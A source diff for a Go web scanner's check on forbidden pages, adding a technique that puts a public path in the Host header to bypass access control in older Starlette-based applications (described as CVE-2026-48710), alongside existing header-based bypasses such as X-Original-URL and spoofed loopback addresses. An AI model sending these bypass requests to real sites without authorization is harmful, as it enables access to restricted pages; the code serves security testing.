@@ -44,7 +44,14 @@ const maxForbiddenTargets = 20
 //     the path, on a request for /;
 //   - the client's address as loopback, in the headers proxies set
 //     (X-Forwarded-For, X-Real-IP, X-Client-IP, X-Custom-IP-Authorization,
-//     Forwarded), for rules that allow localhost.
+//     Forwarded), for rules that allow localhost;
+//   - a public path in the Host header (Host: example.com/login?yw=):
+//     Starlette before 1.0.1 builds request.url from the Host header and
+//     the path, so its path is the public one, while the router routes the
+//     real one, and middleware that lets public paths through by
+//     request.url passes it (CVE-2026-48710, "BadHost"; FastAPI
+//     applications, LiteLLM, vLLM). Sent by hand: Go's client refuses
+//     such a Host header.
 //
 // A way that gets a page (2xx) counts when the page isn't the refusal, nor
 // the home page, nor what the same way gets for a path that doesn't exist
@@ -73,6 +80,9 @@ type bypass struct {
 	name    string
 	path    func(p string) string // the request's path (escaped)
 	headers func(p string) map[string]string
+	// host, if set, is the Host header to send for the site's own host
+	// (the request is written by hand).
+	host func(h string) string
 	// replaces says the way names no page of its own (the last segment
 	// becomes spaces): it can't be held to a sibling's answer, so a
 	// sibling that doesn't exist must be refused instead, and this
@@ -131,6 +141,12 @@ var bypasses = []bypass{
 		headers: func(p string) map[string]string { return map[string]string{"X-Original-URL": p} }},
 	{name: "X-Rewrite-URL", path: func(string) string { return "/" },
 		headers: func(p string) map[string]string { return map[string]string{"X-Rewrite-URL": p} }},
+	{name: "path in the Host header (/)", path: func(p string) string { return p },
+		host: func(h string) string { return h + "/?yw=" }},
+	{name: "path in the Host header (/login)", path: func(p string) string { return p },
+		host: func(h string) string { return h + "/login?yw=" }},
+	{name: "path in the Host header (/health)", path: func(p string) string { return p },
+		host: func(h string) string { return h + "/health?yw=" }},
 	{name: "loopback client address", path: func(p string) string { return p },
 		headers: func(string) map[string]string {
 			return map[string]string{"X-Forwarded-For": "127.0.0.1", "X-Real-IP": "127.0.0.1", "X-Client-IP": "127.0.0.1",
@@ -201,6 +217,9 @@ func (Forbidden) Run(ctx context.Context, env *engine.Env) error {
 			ev.Label = "With the " + b.name
 			ev.Data = map[string]string{"technique": b.name, "refused_status": strconv.Itoa(t.Response.StatusCode),
 				"status": strconv.Itoa(ex.Response.StatusCode), "request": ex.Request.URL.RequestURI()}
+			if b.host != nil {
+				ev.Data["headers"] = "Host: " + b.host(t.Request.URL.Host)
+			}
 			if b.headers != nil {
 				var hs []string
 				for k, v := range b.headers(p) {
@@ -263,6 +282,17 @@ func tryBypass(ctx context.Context, env *engine.Env, u *url.URL, b bypass, p str
 	req, err := http.NewRequestWithContext(ctx, http.MethodGet, target, nil)
 	if err != nil {
 		return nil
+	}
+	if b.host != nil {
+		host := b.host(u.Host)
+		hdr := "GET " + raw + " HTTP/1.1\r\nHost: " + host + "\r\nUser-Agent: " + env.HTTP.UserAgent() +
+			"\r\nAccept: */*\r\nConnection: close\r\n\r\n"
+		req.Header.Set("Host", host)
+		ex, err := env.HTTP.SendRaw(ctx, u, []byte(hdr), req)
+		if err != nil {
+			return nil
+		}
+		return ex
 	}
 	// The path as written: %2e and %20 kept, // not cleaned. A path that
 	// starts with // can only be sent in absolute form (GET
